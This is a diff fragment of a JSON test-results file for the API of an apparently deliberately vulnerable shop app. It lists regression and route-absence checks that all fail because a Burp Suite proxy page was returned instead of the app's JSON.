+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 15ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"success\""
+      ],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-054",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Home product listing",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/list",
+      "method": "GET",
+      "parameter": "limit",
+      "payload": "8",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 14,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 14ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"\"products\"\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-055",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Category listing",
+      "mode": "vulnerable",
+      "endpoint": "/api/categories/list",
+      "method": "GET",
+      "parameter": null,
+      "payload": "",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"categories\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 13,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 13ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"\"categories\"\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-056",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Cart view",
+      "mode": "vulnerable",
+      "endpoint": "/api/cart",
+      "method": "GET",
+      "parameter": "sessionId",
+      "payload": "shopease-frontend",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 13,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 13ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"success\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-057",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Review listing",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/reviews",
+      "method": "GET",
+      "parameter": "product_id",
+      "payload": "1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"reviews\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 14,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 14ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"\"reviews\"\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-058",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Challenge catalog",
+      "mode": "vulnerable",
+      "endpoint": "/api/challenges/catalog",
+      "method": "GET",
+      "parameter": null,
+      "payload": "",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"total\":50"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 15,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 15ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"\"total\":50\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-059",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Current-user leaderboard",
+      "mode": "vulnerable",
+      "endpoint": "/api/challenges/leaderboard",
+      "method": "GET",
+      "parameter": null,
+      "payload": "",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"leaderboard\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 14,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 14ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "missing \"\"leaderboard\"\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-060",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure login route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/auth/login-secure",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "x",
+        "password": "x"
+      },
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 3,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 3ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "status 200 not in [404]",
+        "missing \"Endpoint not found\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-061",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure product search route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/products/search-secure",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x",
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 13,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 13ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "status 200 not in [404]",
+        "missing \"Endpoint not found\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-062",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure checkout route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/checkout-secure",
+      "method": "POST",
+      "parameter": "x",
+      "payload": {},
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 3,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 3ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "status 200 not in [404]",
+        "missing \"Endpoint not found\""
+      ],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-063",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure admin route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/admin/users-secure",
+      "method": "GET",
+      "parameter": "search",
+      "payload": "x",
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 13,
+        "response": "<html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-color: #ffffff; }\r\na { word-wrap: break-word; }\r\na:link, a:visited { color: #e06228; text-decoration: none; }\r\na:hover, a:active { color: #404042; text-decoration: underline; }\r\nh1 { font-size: 1.6em; line-height: 1.2em; font-weight: normal; color: #404042; }\r\nh2 { font-size: 1.3em; line-height: 1.2em; padding: 0; margin: 0.8em 0 0.3em 0; font-weight: normal; color: #404042;}\r\n.title, .navbar { color: #ffffff; background: #e06228; padding: 10px 15px; margin: 0 -15px 10px -15px; overflow: hidden; }\r\n.title h1 { color: #ffffff; padding: 0; margin: 0; font-"
+      },
+      "setup": [],
+      "evidence": "200 in 13ms :: <html><head><title>Burp Suite</title>\r\n<style type=\"text/css\">\r\nbody { background: #dedede; font-family: Arial, sans-serif; color: #404042; -webkit-font-smoothing: antialiased; }\r\n#container { padding: 0 15px; margin: 10px auto; background-",
+      "status": "FAIL",
+      "failures": [
+        "status 200 not in [404]",
+        "missing \"Endpoint not found\""
+      ],
+      "severity": "Info"
+    }
+  ]
+}
